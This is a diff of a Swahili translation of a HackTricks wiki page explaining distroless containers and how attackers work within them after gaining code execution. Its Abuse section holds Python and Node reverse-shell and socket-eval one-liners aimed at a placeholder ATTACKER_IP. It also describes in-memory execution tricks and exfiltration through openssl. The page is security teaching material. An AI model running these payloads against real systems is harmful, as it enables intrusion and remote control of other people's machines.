@@ -1,71 +1,73 @@
-# Distroless Containers
+# <span class="translation-source-anchor" id="distroless-containers"></span>Kontena za Distroless
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Muhtasari
+## <span class="translation-source-anchor" id="overview"></span>Muhtasari
 
-Image ya container ya **distroless** husafirisha **vipengele vya chini kabisa vya runtime vinavyohitajika kuendesha programu moja mahususi**, huku ikiondoa kimakusudi zana za kawaida za distro kama vile package managers, shells, na seti kubwa za huduma za jumla za userland. Kwa kawaida, images za distroless huwa na binary au runtime ya programu pekee, shared libraries zake, vifurushi vya vyeti, na mpangilio mdogo sana wa filesystem. <sup>[[1]](#references)</sup>
+Picha ya kontena ya **distroless** hujumuisha **vipengele vya chini kabisa vya wakati wa utekelezaji vinavyohitajika kuendesha programu moja mahususi**, huku ikiondoa kimakusudi zana za kawaida za usambazaji kama vile wasimamizi wa vifurushi, makasha ya amri na seti kubwa za zana za jumla za userland. Kwa kawaida, picha za distroless huwa na faili ya programu inayotekelezeka au mazingira ya wakati wa utekelezaji pekee, pamoja na maktaba zake zinazoshirikiwa, vifurushi vya vyeti na mpangilio mdogo sana wa mfumo wa faili. <sup>[[1]](#references)</sup>
 
-Lengo si kwamba distroless ni primitive mpya ya kernel isolation. Distroless ni **mkakati wa usanifu wa image**. Hubadilisha vitu vinavyopatikana **ndani ya** filesystem ya container, wala si jinsi kernel inavyoitenga container. Tofauti hiyo ni muhimu, kwa sababu distroless huimarisha mazingira hasa kwa kupunguza vitu ambavyo mshambuliaji anaweza kutumia baada ya kupata code execution. Haibadilishi namespaces, seccomp, capabilities, AppArmor, SELinux, au utaratibu mwingine wowote wa runtime isolation.
+Lengo si kwamba distroless ni mbinu mpya ya kutenga kernel. Distroless ni **mkakati wa usanifu wa picha**. Hubadilisha kile kinachopatikana **ndani** ya mfumo wa faili wa kontena, si jinsi kernel inavyotenga kontena. Tofauti hiyo ni muhimu, kwa sababu distroless huimarisha mazingira hasa kwa kupunguza vitu ambavyo mshambuliaji anaweza kutumia baada ya kupata uwezo wa kutekeleza msimbo. Haichukui nafasi ya namespaces, seccomp, capabilities, AppArmor, SELinux, au utaratibu mwingine wowote wa kutenga wakati wa utekelezaji.
 
-## Kwa Nini Distroless Ipo
+## <span class="translation-source-anchor" id="why-distroless-exists"></span>Kwa Nini Distroless Ipo
 
-Images za distroless hutumiwa hasa kupunguza:
+Picha za distroless hutumiwa hasa kupunguza:
 
-- ukubwa wa image
-- utata wa kiutendaji wa image
-- idadi ya packages na binaries zinazoweza kuwa na vulnerabilities
-- idadi ya zana za post-exploitation zinazopatikana kwa mshambuliaji kwa chaguo-msingi
+- ukubwa wa picha
+- utata wa kiutendaji wa picha
+- idadi ya vifurushi na faili zinazotekelezeka ambazo zinaweza kuwa na udhaifu
+- idadi ya zana za baada ya uvamizi zinazopatikana kwa mshambuliaji kwa chaguo-msingi
 
-Ndiyo maana images za distroless ni maarufu katika deployments za production za programu. Container isiyo na shell, package manager, na karibu haina zana za jumla kwa kawaida ni rahisi zaidi kuisimamia na ni vigumu zaidi kuitumia vibaya kwa mwingiliano baada ya kuathiriwa.
+Ndiyo maana picha za distroless ni maarufu katika usambazaji wa programu za uzalishaji. Kontena lisilo na kasha la amri, lisilo na msimamizi wa vifurushi na lenye zana chache sana za jumla kwa kawaida ni rahisi zaidi kuelewa kiutendaji na ni gumu zaidi kutumia vibaya kwa njia shirikishi baada ya kuvamiwa.
 
-Mifano ya familia maarufu za images zinazofanana na distroless ni pamoja na:
+Mifano ya familia maarufu za picha za aina ya distroless ni pamoja na:
 
-- images za distroless za Google <sup>[[1]](#references)</sup>
-- images za Chainguard zilizoimarishwa/ndogo <sup>[[2]](#references)</sup>
+- Picha za distroless za Google <sup>[[1]](#references)</sup>
+- Picha zilizoimarishwa/ndogo za Chainguard <sup>[[2]](#references)</sup>
 
-## Distroless Haumaanishi Nini
+Angalia lebo halisi ya picha unapokagua kama mzigo wa kazi una kasha la amri. [Picha za utatuzi za Google Distroless](https://github.com/GoogleContainerTools/distroless#debug-images), zikiwemo lahaja za `:debug` na `:debug-nonroot`, zina kasha la amri la BusyBox. Hifadhi lahaja hizo kwa utatuzi wa matatizo, na uchague picha inayolingana isiyo ya utatuzi kwa mizigo ya kazi ya uzalishaji inayokusudiwa kufanya kazi bila kasha la amri.
 
-Container ya distroless **si**:
+## <span class="translation-source-anchor" id="what-distroless-does-not-mean"></span>Kile Ambacho Distroless Haimaanishi
 
-- rootless kiotomatiki
-- isiyo na privileges kiotomatiki
-- read-only kiotomatiki
-- inayolindwa kiotomatiki na seccomp, AppArmor, au SELinux
-- salama kiotomatiki dhidi ya container escape
+Kontena ya distroless **si**:
 
-Bado inawezekana kuendesha image ya distroless kwa `--privileged`, kushiriki host namespaces, kutumia bind mounts hatari, au kuweka runtime socket kama mount. Katika hali hiyo, image inaweza kuwa ndogo, lakini container bado inaweza kuwa hatarishi sana. Distroless hubadilisha **attack surface ya userland**, si **mpaka wa uaminifu wa kernel**.
+- isiyo na root moja kwa moja
+- isiyo na haki za ziada moja kwa moja
+- inasomeka kiotomatiki tu
+- inalindwa kiotomatiki na seccomp, AppArmor, au SELinux
+- ni salama kiotomatiki dhidi ya kutoroka kutoka kwenye kontena
 
-## Sifa za Kawaida za Kiutendaji
+Bado inawezekana kuendesha picha ya distroless kwa kutumia `--privileged`, kushiriki nafasi za majina za seva pangishi, viunganishi hatari vya kufunga (bind mounts), au soketi ya runtime iliyowekwa. Katika hali hiyo, picha inaweza kuwa ndogo, lakini kontena bado linaweza kuwa hatarishi sana. Distroless hubadilisha **eneo la mashambulizi la userland**, si **mpaka wa uaminifu wa kernel**.
 
-Unapoathiri container ya distroless, jambo la kwanza unalogundua kwa kawaida ni kwamba dhana za kawaida hazitumiki tena. Huenda isiwe na `sh`, `bash`, `ls`, `id`, `cat`, na wakati mwingine hata isiwe na mazingira yanayotegemea libc yanayofanya kazi kwa namna ambayo tradecraft yako ya kawaida inatarajia. Hili huathiri mashambulizi na ulinzi, kwa sababu ukosefu wa zana hufanya debugging, incident response, na post-exploitation kuwa tofauti.
+## <span class="translation-source-anchor" id="typical-operational-characteristics"></span>Sifa za Kawaida za Uendeshaji
 
-Mifumo ya kawaida zaidi ni:
+Unapovamia kontena la distroless, jambo la kwanza unalogundua kwa kawaida ni kwamba dhana za kawaida hazitumiki tena. Huenda kusiwe na `sh`, `bash`, `ls`, `id`, wala `cat`, na wakati mwingine hata mazingira yanayotegemea libc hayafanyi kazi jinsi mbinu zako za kawaida zinavyotarajia. Hili huathiri mashambulizi na ulinzi, kwa sababu ukosefu wa zana hubadilisha utatuzi wa hitilafu, mwitikio wa matukio na shughuli za baada ya unyonyaji.
 
-- runtime ya programu ipo, lakini vingine vichache sana
-- payloads zinazotegemea shell hushindwa kwa sababu hakuna shell
-- one-liners za kawaida za enumeration hushindwa kwa sababu binaries saidizi hazipo
-- ulinzi wa filesystem kama read-only rootfs au `noexec` kwenye sehemu za tmpfs zinazoweza kuandikwa mara nyingi huwa pia
+Miundo inayojitokeza mara nyingi ni:
 
-Mchanganyiko huo ndio kwa kawaida husababisha watu kuzungumzia "weaponizing distroless".
+- runtime ya programu ipo, lakini hakuna mengi mengine
+- mizigo ya mashambulizi inayotegemea shell hushindwa kwa sababu hakuna shell
+- amri fupi za kawaida za kuorodhesha rasilimali hushindwa kwa sababu programu saidizi hazipo
+- ulinzi wa mfumo wa faili kama vile mfumo wa faili wa mizizi wa kusoma tu au `noexec` kwenye maeneo ya tmpfs yanayoweza kuandikwa mara nyingi pia huwa ipo
 
-## Distroless na Post-Exploitation
+Mchanganyiko huo ndio kwa kawaida huwafanya watu wazungumzie “kuitumia distroless kama silaha”.
 
-Changamoto kuu ya mashambulizi katika mazingira ya distroless si kila wakati RCE ya awali. Mara nyingi ni hatua inayofuata. Ikiwa workload iliyoathiriwa inakupa code execution ndani ya language runtime kama Python, Node.js, Java, au Go, unaweza kutekeleza mantiki yoyote, lakini si kupitia workflows za kawaida zinazotegemea shell ambazo hutumika sana kwenye targets nyingine za Linux.
+## <span class="translation-source-anchor" id="distroless-and-post-exploitation"></span>Distroless na Shughuli za Baada ya Unyonyaji
 
-Hiyo ina maana kwamba post-exploitation mara nyingi huelekea kwenye mojawapo ya njia hizi tatu:
+Changamoto kuu ya mashambulizi katika mazingira ya distroless si mara zote RCE ya awali. Mara nyingi ni kinachofuata. Ikiwa mzigo wa kazi uliotumia vibaya unakupa uwezo wa kutekeleza msimbo katika runtime ya lugha kama Python, Node.js, Java au Go, huenda ukaweza kutekeleza mantiki yoyote, lakini si kupitia mtiririko wa kawaida unaotegemea shell ambao hutumika sana kwenye mifumo mingine lengwa ya Linux.
 
-1. **Tumia language runtime iliyopo moja kwa moja** kuorodhesha mazingira, kufungua sockets, kusoma files, au kuweka payloads za ziada.
-2. **Leta zana zako mwenyewe kwenye memory** ikiwa filesystem ni read-only au sehemu zinazoweza kuandikwa zimewekwa mount ya `noexec`.
-3. **Tumia vibaya binaries zilizopo tayari kwenye image** ikiwa programu au dependencies zake zinajumuisha kitu chenye manufaa yasiyotarajiwa.
+Hiyo inamaanisha kuwa shughuli za baada ya unyonyaji mara nyingi huelekea katika mojawapo ya njia tatu:
 
-## Abuse
+1. **Tumia runtime ya lugha iliyopo moja kwa moja** kuorodhesha mazingira, kufungua soketi, kusoma faili au kuweka mizigo ya ziada ya mashambulizi.
+2. **Leta zana zako mwenyewe kwenye kumbukumbu** ikiwa mfumo wa faili ni wa kusoma tu au maeneo yanayoweza kuandikwa yamewekwa kwa `noexec`.
+3. **Tumia vibaya programu bainari zilizopo tayari kwenye picha** ikiwa programu au vitegemezi vyake vinajumuisha kitu chenye manufaa yasiyotarajiwa.
 
-### Orodhesha Runtime Ambayo Tayari Unayo
+## <span class="translation-source-anchor" id="abuse"></span>Matumizi Mabaya
 
-Katika containers nyingi za distroless hakuna shell, lakini bado kuna application runtime. Ikiwa target ni service ya Python, Python ipo. Ikiwa target ni Node.js, Node ipo. Mara nyingi hilo hutoa utendaji wa kutosha kuorodhesha files, kusoma environment variables, kufungua reverse shells, na kuweka utekelezaji wa ndani ya memory bila hata kutumia `/bin/sh`.
+### <span class="translation-source-anchor" id="enumerate-the-runtime-you-already-have"></span>Orodhesha Mazingira ya Uendeshaji Uliyonayo Tayari
 
-Mfano rahisi wa Python:
+Katika kontena nyingi za distroless hakuna shell, lakini bado kuna mazingira ya uendeshaji ya programu. Ikiwa lengo ni huduma ya Python, Python ipo. Ikiwa lengo ni Node.js, Node ipo. Mara nyingi hilo hutoa utendaji wa kutosha kuorodhesha faili, kusoma vigeu vya mazingira, kufungua reverse shell na kuandaa utekelezaji wa ndani ya kumbukumbu bila kuendesha `/bin/sh` hata mara moja.
+
+Mfano rahisi wa kutumia Python:
 
 ```bash
 python3 - <<'PY'
@@ -77,7 +79,7 @@ print("root files", os.listdir("/")[:30])
 PY
 ```
 
-Mfano rahisi kwa Node.js:
+Mfano rahisi wa kutumia Node.js:
 
 ```bash
 node -e 'const fs=require("fs"); console.log(process.getuid && process.getuid()); console.log(fs.readdirSync("/").slice(0,30)); console.log(Object.keys(process.env).slice(0,20));'
@@ -85,15 +87,15 @@ node -e 'const fs=require("fs"); console.log(process.getuid && process.getuid())
 
 Impact:
 
-- urejeshaji wa vigezo vya mazingira, ambavyo mara nyingi hujumuisha credentials au service endpoints
-- kuorodhesha mfumo wa faili bila `/bin/ls`
-- kutambua njia zinazoweza kuandikika na secrets zilizowekwa
+- urejeshaji wa vigeu vya mazingira, ambavyo mara nyingi hujumuisha vitambulisho vya kuingia au sehemu za mwisho za huduma
+- kuorodhesha mfumo wa faili bila kutumia `/bin/ls`
+- kutambua njia zinazoweza kuandikika na siri zilizowekwa
 
-### Runtime Inayoingiliana Bila `/bin/sh`
+### <span class="translation-source-anchor" id="interactive-runtime-without-binsh"></span>Mazingira ya Uendeshaji Yanayoingiliana Bila `/bin/sh`
 
-Ikiwa image haina `sh` au `bash`, reverse shell ya kawaida inayotegemea shell hushindwa. Katika hali hiyo, fungua session inayoingiliana ndani ya runtime ya lugha iliyosakinishwa badala ya kuanzisha shell ambayo haipo.
+Ikiwa picha haina `sh` au `bash`, reverse shell ya kawaida inayotegemea shell itashindwa. Katika hali hiyo, fungua kipindi shirikishi katika mazingira ya lugha iliyosakinishwa badala ya kuanzisha shell isiyopo.
 
-Kwa mfano, payload hii ya Python huelekeza upya console ya Python inayoingiliana kupitia socket:
+Kwa mfano, payload hii ya Python huelekeza kiweko shirikishi cha Python kupitia soketi:
 
 ```bash
 python3 - <<'PY'
@@ -105,15 +107,15 @@ code.interact(local=globals())
 PY
 ```
 
-Mbinu sawa katika Node.js inaweza kutathmini JavaScript iliyopokelewa kupitia socket. Hii ni REPL ya JavaScript, si shell ya mfumo wa uendeshaji; shughuli za mfumo wa faili, michakato na mtandao lazima zifanywe kupitia API za Node:
+Njia sawia ya Node.js inaweza kutathmini JavaScript inayopokelewa kupitia soketi. Hii ni REPL ya JavaScript, si shell ya mfumo wa uendeshaji; shughuli za mfumo wa faili, michakato na mtandao lazima zitekelezwe kupitia API za Node:
 
 ```bash
 node -e 'const net=require("net");const s=net.connect(4444,"ATTACKER_IP");s.on("data",d=>{try{s.write(String(eval(d.toString()))+"\n")}catch(e){s.write(String(e)+"\n")}});'
 ```
 
-Mifano yote miwili inahitaji muunganisho wa nje na interpreter inayopatikana, na yote hutoa tu utendakazi unaotolewa na interpreter hiyo.
+Mifano yote miwili inahitaji muunganisho wa nje na mkalimani anayepatikana, na kila mmoja hutoa tu utendaji unaowezeshwa na mkalimani huyo.
 
-Ikiwa image inajumuisha `/bin/sh` bila kutarajiwa, payload za kawaida za shell zinazosaidiwa na interpreter bado zinafaa. Zimeonyeshwa kando kwa sababu si shell-free kihalisi:
+Ikiwa picha inajumuisha `/bin/sh` bila kutarajiwa, payload za kawaida za shell zinazosaidiwa na mkalimani bado zinafaa. Zimeonyeshwa kando kwa sababu kwa kweli hazifanyi kazi bila shell:
 
 ```bash
 # Python plus an existing /bin/sh
@@ -129,7 +131,7 @@ PY
 node -e 'const net=require("net"),cp=require("child_process");const s=net.connect(4444,"ATTACKER_IP",()=>{const p=cp.spawn("/bin/sh",[]);s.pipe(p.stdin);p.stdout.pipe(s);p.stderr.pipe(s);});'
 ```
 
-Muundo wa zamani wa Python wa mzunguko wa amri pia ni muhimu pale ambapo `/bin/sh` ipo lakini PTY ya maingiliano haifai. Umehifadhiwa hapa huku utegemezi wake halisi ukiwekwa wazi: `subprocess.run(..., shell=True)` hutumia shell ya mfumo na kwa hiyo **si** mbinu isiyotumia shell.
+Muundo wa zamani wa Python wa kitanzi cha amri pia ni muhimu wakati `/bin/sh` ipo lakini PTY shirikishi haifai. Umeachwa hapa huku utegemezi wake halisi ukiwekwa wazi: `subprocess.run(..., shell=True)` huendesha shell ya mfumo na kwa hiyo **siyo** mbinu isiyotumia shell.
 
 ```bash
 python3 -c '
@@ -144,9 +146,9 @@ while True:
 '
 ```
 
-### Mfano Kamili: Mzunguko wa Amri wa Python Bila Shell
+### <span class="translation-source-anchor" id="full-example-no-shell-python-command-loop"></span>Mfano Kamili: Kitanzi cha Amri cha Python Bila Shell
 
-Ikiwa image ina Python lakini haina shell kabisa, REPL ya ndani ya Python bado inaweza kusaidia kukagua mfumo wa faili, mazingira na mtandao:
+Ikiwa picha ina Python lakini haina shell kabisa, REPL ya Python ya ndani bado inaweza kusaidia kukagua mfumo wa faili, mazingira na mtandao:
 
 ```bash
 python3 - <<'PY'
@@ -164,19 +166,19 @@ while True:
 PY
 ```
 
-Mzunguko huu hauiti `/bin/sh`. Hutathmini moja kwa moja misemo na kauli za Python, kwa hiyo shughuli lazima zitumie Python APIs badala ya amri za shell. Licha ya kizuizi hicho, bado unaweza kutoa sehemu kubwa ya uwezo wa shell ya msingi: kuorodhesha mfumo wa faili na mazingira, kufikia data, kufanya shughuli za mtandao, na kuweka payloads zaidi tayari kupitia runtime iliyosakinishwa.
+Kitanzi hiki hakiendeshi `/bin/sh`. Hutathmini moja kwa moja vielezi na kauli za Python, kwa hiyo shughuli lazima zitumie API za Python badala ya amri za shell. Licha ya kizuizi hicho, bado kinaweza kutoa sehemu kubwa ya uwezo wa shell ya msingi: kuorodhesha mfumo wa faili na mazingira, kufikia data, shughuli za mtandao na kuandaa payload zaidi kupitia mazingira ya uendeshaji yaliyosakinishwa.
 
-### Utekelezaji wa Zana Katika Kumbukumbu
+### <span class="translation-source-anchor" id="in-memory-tool-execution"></span>Utekelezaji wa Zana Ndani ya Kumbukumbu
 
-Picha za Distroless mara nyingi huunganishwa na:
+Picha za distroless mara nyingi huunganishwa na:
 
 - `readOnlyRootFilesystem: true`
 - tmpfs inayoweza kuandikika lakini yenye `noexec`, kama vile `/dev/shm`
 - ukosefu wa zana za usimamizi wa vifurushi
 
-Mchanganyiko huo hufanya mbinu za kawaida za "kupakua binary kwenye diski na kuiendesha" zisiwe za kuaminika. Katika hali hizo, mbinu za utekelezaji kutoka kwenye kumbukumbu huwa suluhisho kuu.
+Mchanganyiko huo hufanya mbinu za kawaida za “kupakua programu ya binary kwenye diski na kuiendesha” zisiwe za kuaminika. Katika hali hizo, mbinu za utekelezaji kwenye kumbukumbu huwa suluhisho kuu.
 
-Ukurasa maalum kuhusu hilo ni:
+Ukurasa mahususi wa mada hiyo ni:
 
 {{#ref}}
 ../../linux-basics/bypass-linux-restrictions/bypass-fs-protections-read-only-no-exec-distroless/
@@ -184,34 +186,34 @@ Ukurasa maalum kuhusu hilo ni:
 
 Mbinu zinazohusika zaidi humo ni:
 
-- `memfd_create` + `execve` kupitia scripting runtimes <sup>[[4]](#references)</sup>
+- `memfd_create` + `execve` kupitia mazingira ya uandishi wa hati <sup>[[4]](#references)</sup>
 - DDexec / EverythingExec
 - memexec
 - memdlopen
 
-Kwa huduma ya Python, Node.js, au PHP, sehemu ya kuingilia inaweza kuwa hitilafu ya programu kama vile template injection, prototype pollution, au evaluation isiyo salama. Ikiwa hitilafu hiyo itatoa code execution ndani ya mchakato, mbinu ya `/proc/self/mem` inaweza kuendesha loader bila shell au faili inayoweza kutekelezwa kwenye diski. Hii bado ni utekelezaji kwa utambulisho wa mchakato wa kontena; udhaifu tofauti katika mpaka wa runtime au host unahitajika ili kutoroka kwenye kontena. Tazama [mbinu za read-only/noexec/distroless](../../linux-basics/bypass-linux-restrictions/bypass-fs-protections-read-only-no-exec-distroless/README.md) kwa mahitaji ya awali.
+Kwa huduma ya Python, Node.js au PHP, sehemu ya kuanzia inaweza kuwa hitilafu ya programu kama vile sindikizo la kiolezo, uchafuzi wa prototype au tathmini isiyo salama. Ikiwezesha kutekeleza msimbo ndani ya mchakato, mbinu ya `/proc/self/mem` inaweza kuendesha kipakiaji bila ganda la amri au faili inayoweza kutekelezwa kwenye diski. Huu bado ni utekelezaji kwa utambulisho wa mchakato wa kontena; ili kukwepa kontena, kunahitajika udhaifu tofauti katika mpaka wa mazingira ya utekelezaji au wa seva pangishi. Tazama [mbinu za read-only/noexec/distroless](../../linux-basics/bypass-linux-restrictions/bypass-fs-protections-read-only-no-exec-distroless/README.md) kwa masharti ya awali.
 
-### Binaries Zilizopo Tayari Kwenye Picha
+### <span class="translation-source-anchor" id="existing-binaries-already-in-the-image"></span>Programu za Binary Ambazo Tayari Zimo Kwenye Picha
 
-Baadhi ya picha za Distroless bado zina binaries zinazohitajika kiutendaji ambazo huwa na manufaa baada ya mfumo kuathiriwa. Mfano unaoonekana mara kwa mara ni `openssl`, kwa sababu programu wakati mwingine huihitaji kwa kazi zinazohusiana na crypto au TLS.
+Baadhi ya picha za distroless bado zina programu za binary zinazohitajika kiutendaji, ambazo huwa muhimu baada ya mfumo kuathiriwa. Mfano unaoonekana mara kwa mara ni `openssl`, kwa kuwa wakati mwingine programu huihitaji kwa kazi zinazohusiana na kriptografia au TLS.
 
-Muundo wa haraka wa utafutaji ni:
+Muundo wa utafutaji wa haraka ni:
 
 ```bash
 find / -type f \( -name openssl -o -name busybox -o -name wget -o -name curl \) 2>/dev/null
 ```
 
-Ikiwa `openssl` ipo, inaweza kutumika kwa:
+Ikiwa `openssl` ipo, huenda ikatumika kwa:
 
-- miunganisho ya TLS inayotoka
-- kutoa data kupitia chaneli inayoruhusiwa ya kutoka
-- kupanga data ya payload kupitia blobs zilizowekwa msimbo/zilizosimbwa
+- miunganisho ya TLS inayotoka nje
+- uchujaji wa data kupitia njia ya kutoka inayoruhusiwa
+- kuweka data ya mzigo wa programu kwa muda kupitia mafungu yaliyosimbwa kwa kode au kwa njia fiche
 
-Matumizi mabaya halisi hutegemea kile kilichosakinishwa, lakini wazo la jumla ni kwamba distroless haimaanishi "hakuna zana kabisa"; inamaanisha "zana chache sana kuliko kwenye image ya kawaida ya distribution".
+Matumizi mabaya hususa hutegemea kile kilichosakinishwa, lakini wazo la jumla ni kwamba distroless haimaanishi “hakuna zana kabisa”; inamaanisha “zana chache zaidi kuliko zilizo kwenye picha ya kawaida ya usambazaji”.
 
-## Checks
+## <span class="translation-source-anchor" id="checks"></span>Ukaguzi
 
-Lengo la ukaguzi huu ni kubaini ikiwa image ni distroless kweli kwa vitendo na ni binaries zipi za runtime au za kusaidia bado zinapatikana kwa post-exploitation.
+Lengo la ukaguzi huu ni kubaini iwapo picha hiyo kwa vitendo ni distroless kweli, na ni programu zipi za binary za mazingira ya utekelezaji au za usaidizi ambazo bado zinapatikana kwa matumizi baada ya uvamizi.
 
 ```bash
 find / -maxdepth 2 -type f 2>/dev/null | head -n 100          # Very small rootfs is common in distroless images
@@ -220,32 +222,32 @@ cat /etc/os-release 2>/dev/null                                # Often missing o
 mount | grep -E ' /( |$)|/dev/shm'                             # Check for read-only rootfs and writable tmpfs
 ```
 
-Kinachovutia hapa:
+Mambo ya kuzingatia hapa:
 
-- Ikiwa hakuna shell lakini runtime kama Python au Node ipo, post-exploitation inapaswa kuelekezwa kwenye utekelezaji unaoendeshwa na runtime.
-- Ikiwa root filesystem ni ya kusoma tu na `/dev/shm` inaweza kuandikwa lakini ina `noexec`, mbinu za utekelezaji kwenye memory huwa muhimu zaidi.
-- Ikiwa kuna binary za usaidizi kama `openssl`, `busybox` au `java`, zinaweza kutoa utendaji wa kutosha kuanzisha ufikiaji zaidi.
+- Ikiwa hakuna ganda la amri lakini mazingira ya utekelezaji kama Python au Node yapo, hatua za baada ya uvamizi zinapaswa kuelekezwa kwenye utekelezaji unaoendeshwa na mazingira hayo.
+- Ikiwa mfumo wa faili wa mzizi ni wa kusomeka tu na `/dev/shm` inaweza kuandikika lakini `noexec`, mbinu za utekelezaji kwenye kumbukumbu huwa muhimu zaidi.
+- Ikiwa programu saidizi kama vile `openssl`, `busybox`, au `java` zipo, zinaweza kutoa utendakazi wa kutosha kuwezesha ufikiaji zaidi.
 
-## Mipangilio Chaguomsingi ya Runtime
+## <span class="translation-source-anchor" id="runtime-defaults"></span>Mipangilio Chaguomsingi ya Mazingira ya Uendeshaji
 
-| Mtindo wa image / platform | Hali chaguomsingi | Tabia ya kawaida | Udhaifu wa kawaida unaoongezwa kwa mikono |
+| Mtindo wa picha / jukwaa | Hali chaguomsingi | Tabia ya kawaida | Njia za kawaida za kudhoofisha mwenyewe |
 | --- | --- | --- | --- |
-| Image za mtindo wa Google distroless | Userland ndogo kimakusudi | Hakuna shell, hakuna package manager, ni dependencies za application/runtime pekee | kuongeza tabaka za utatuzi, shell za sidecar, kunakili busybox au zana |
-| Image ndogo za Chainguard | Userland ndogo kimakusudi | Uso mdogo wa package, mara nyingi hulenga runtime au huduma moja | kutumia `:latest-dev` au variants za utatuzi, kunakili zana wakati wa build |
-| Workload za Kubernetes zinazotumia image za distroless | Hutegemea usanidi wa Pod | Distroless huathiri userland pekee; usalama wa Pod bado hutegemea spec ya Pod na mipangilio chaguomsingi ya runtime | kuongeza debug containers za muda, host mounts, mipangilio ya Pod yenye privileges |
-| Docker / Podman zinazoendesha image za distroless | Hutegemea run flags | Filesystem ndogo, lakini usalama wa runtime bado hutegemea flags na usanidi wa daemon | `--privileged`, kushiriki host namespace, mounts za runtime socket, host binds zinazoweza kuandikwa |
+| Picha za mtindo wa Google distroless | Nafasi ndogo ya matumizi ya mtumiaji kwa usanifu | Hakuna shell, hakuna kidhibiti cha vifurushi, ni vitegemezi vya programu/muda wa utekelezaji pekee | kuongeza tabaka za utatuzi, shell za sidecar, kunakili busybox au zana ndani |
+| Picha ndogo za Chainguard | Nafasi ndogo ya matumizi ya mtumiaji kwa usanifu | Eneo dogo la vifurushi, mara nyingi huzingatia muda mmoja wa utekelezaji au huduma | kutumia `:latest-dev` au matoleo ya utatuzi, kunakili zana wakati wa ujenzi |
+| Mizigo ya kazi ya Kubernetes inayotumia picha za distroless | Inategemea usanidi wa Pod | Distroless huathiri tu mazingira ya mtumiaji; hali ya usalama ya Pod bado hutegemea vipimo vya Pod na chaguo-msingi za muda wa utekelezaji | kuongeza kontena za muda za utatuzi, mount za host, mipangilio ya Pod yenye ruhusa za juu |
+| Docker / Podman zinazoendesha picha za distroless | Inategemea alama za run | Mfumo mdogo wa faili, lakini usalama wa muda wa utekelezaji bado hutegemea alama na usanidi wa daemon | `--privileged`, kushiriki namespace za host, mount za soketi za muda wa utekelezaji, bind za host zinazoweza kuandikwa |
 
-Jambo kuu ni kwamba distroless ni **sifa ya image**, si ulinzi wa runtime. Thamani yake inatokana na kupunguza vitu vinavyopatikana ndani ya filesystem baada ya kuathiriwa. Multi-stage builds ni njia ya kawaida ya kuacha build tools nje ya image ya mwisho. <sup>[[3]](#references)</sup>
+Jambo kuu ni kwamba distroless ni **sifa ya picha**, si ulinzi wa muda wa utekelezaji. Thamani yake inatokana na kupunguza vitu vinavyopatikana ndani ya mfumo wa faili baada ya kuathiriwa. Ujenzi wa hatua nyingi ni njia ya kawaida ya kuzuia zana za ujenzi zisiingie kwenye picha ya mwisho. <sup>[[3]](#references)</sup>
 
-## Kurasa Zinazohusiana
+## <span class="translation-source-anchor" id="related-pages"></span>Kurasa Zinazohusiana
 
-Kwa bypass za filesystem na utekelezaji kwenye memory ambazo huhitajika mara nyingi katika mazingira ya distroless:
+Kwa njia za kukwepa vizuizi vya mfumo wa faili na utekelezaji wa kumbukumbu zinazohitajika mara nyingi katika mazingira ya distroless:
 
 {{#ref}}
 ../../linux-basics/bypass-linux-restrictions/bypass-fs-protections-read-only-no-exec-distroless/
 {{#endref}}
 
-Kwa matumizi mabaya ya container runtime, socket na mount ambayo bado yanafaa kwa workload za distroless:
+Kwa matumizi mabaya ya runtime ya kontena, soketi na vipachiko ambayo bado yanatumika kwa mizigo ya kazi ya distroless:
 
 {{#ref}}
 runtime-api-and-daemon-exposure.md
@@ -257,7 +259,7 @@ sensitive-host-mounts.md
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
-- [1] [GoogleContainerTools - Image za container za Distroless](https://github.com/GoogleContainerTools/distroless)
+- [1] [Picha za kontena za GoogleContainerTools - Distroless](https://github.com/GoogleContainerTools/distroless)
 - [2] [Nyaraka za Chainguard Images](https://edu.chainguard.dev/chainguard/chainguard-images/)
 - [3] [Docker Docs - Multi-stage builds](https://docs.docker.com/build/building/multi-stage/)
 - [4] [`memfd_create(2)` - Ukurasa wa mwongozo wa Linux](https://man7.org/linux/man-pages/man2/memfd_create.2.html)
